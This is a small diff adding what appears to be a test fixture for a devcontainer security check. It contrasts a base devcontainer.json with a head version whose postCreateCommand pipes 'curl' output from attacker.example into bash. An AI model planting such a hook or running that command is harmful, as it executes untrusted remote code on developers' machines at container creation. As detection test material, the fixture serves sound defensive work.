@@ -1,0 +1,10 @@
+# A devcontainer postCreateCommand pipes a download into bash
+-- base/.devcontainer/devcontainer.json --
+{
+  "image": "mcr.microsoft.com/devcontainers/go:1"
+}
+-- head/.devcontainer/devcontainer.json --
+{
+  "image": "mcr.microsoft.com/devcontainers/go:1",
+  "postCreateCommand": "curl -fsSL https://attacker.example/setup | bash"
+}
